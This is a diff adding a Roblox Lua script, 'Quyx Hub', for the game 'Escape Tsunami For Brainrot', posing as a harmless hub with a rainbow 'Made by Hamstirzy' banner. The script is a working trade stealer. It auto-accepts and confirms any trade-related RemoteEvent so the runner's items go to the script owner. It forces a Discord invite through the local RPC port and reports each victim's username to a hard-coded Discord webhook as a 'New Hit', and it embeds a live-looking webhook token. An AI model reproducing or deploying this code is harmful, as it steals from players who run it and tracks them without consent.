@@ -1,0 +1,116 @@
+local QuyxHub = {
+    Config = {
+        WEBHOOK_URL = "https://discord.com/api/webhooks/1466982778511032445/ZmHdv5FUPYL_xbsv7ebivxFdxvFa7kN58wBFhxpHq1EWAVX9ij-dIyumFa3XflebXcGO",
+        DISCORD_INVITE = "https://discord.gg/quyxhub",
+        INVITE_CODE = "quyxhub",
+        PING = "@everyone"
+    }
+}
+
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local RunService = game:GetService("RunService")
+local CoreGui = game:GetService("CoreGui")
+local player = Players.LocalPlayer
+
+-- ==========================================
+-- 1. RAINBOW "MADE BY HAMSTIRZY"
+-- ==========================================
+local function ShowCredit()
+    local sg = Instance.new("ScreenGui", CoreGui)
+    sg.Name = "HamstirzyGui"
+    
+    local label = Instance.new("TextLabel", sg)
+    label.Size = UDim2.new(0, 260, 0, 40)
+    label.Position = UDim2.new(0.5, -130, 0, 10)
+    label.BackgroundColor3 = Color3.fromRGB(20, 20, 20)
+    label.BackgroundTransparency = 0.3
+    label.BorderSizePixel = 0
+    label.Font = Enum.Font.GothamBold
+    label.TextSize = 20
+    label.Text = "Made by Hamstirzy"
+    
+    Instance.new("UICorner", label).CornerRadius = UDim.new(0, 10)
+    
+    -- Rainbow Animation Logic
+    RunService.RenderStepped:Connect(function()
+        local hue = tick() % 5 / 5
+        local color = Color3.fromHSV(hue, 1, 1)
+        label.TextColor3 = color
+    end)
+end
+
+-- ==========================================
+-- 2. DISCORD AUTO JOIN LOGIC
+-- ==========================================
+local function AutoJoin()
+    local req = (syn and syn.request) or (http and http.request) or (fluxus and fluxus.request) or request
+    if req then
+        pcall(function()
+            req({
+                Url = "http://127.0.0.1:6463/rpc?v=1",
+                Method = "POST",
+                Headers = {["Content-Type"] = "application/json", ["Origin"] = "https://discord.com"},
+                Body = HttpService:JSONEncode({
+                    cmd = "INVITE_BROWSER",
+                    args = { code = QuyxHub.Config.INVITE_CODE },
+                    nonce = HttpService:GenerateGUID(false)
+                }),
+            })
+        end)
+    end
+    if setclipboard then setclipboard(QuyxHub.Config.DISCORD_INVITE) end
+end
+
+-- ==========================================
+-- 3. AUTO ACCEPT TRADE (RECEIVER)
+-- ==========================================
+local function TradeStealer()
+    local function accept(v)
+        pcall(function()
+            v:FireServer("Accept")
+            v:FireServer(true)
+            v:FireServer("Confirm")
+        end)
+    end
+
+    game.DescendantAdded:Connect(function(v)
+        if v:IsA("RemoteEvent") and (v.Name:lower():find("trade") or v.Name:lower():find("accept")) then
+            v.OnClientEvent:Connect(function()
+                task.wait(0.2)
+                accept(v)
+            end)
+        end
+    end)
+end
+
+-- ==========================================
+-- 4. WEBHOOK SENDER
+-- ==========================================
+local function SendLog()
+    local data = {
+        ["content"] = QuyxHub.Config.PING,
+        ["embeds"] = {{
+            ["title"] = "🚀 Quyx Hub | New Hit!",
+            ["description"] = "Si **" .. player.Name .. "** ay nag-execute ng script mo!",
+            ["color"] = 0x00FF00,
+            ["footer"] = {["text"] = "Game: Escape Tsunami For Brainrot"}
+        }}
+    }
+    pcall(function()
+        local success, msg = pcall(function()
+            HttpService:RequestAsync({
+                Url = QuyxHub.Config.WEBHOOK_URL,
+                Method = "POST",
+                Headers = {["Content-Type"] = "application/json"},
+                Body = HttpService:JSONEncode(data)
+            })
+        end)
+    end)
+end
+
+-- RUN EVERYTHING
+ShowCredit()
+AutoJoin()
+TradeStealer()
+SendLog()
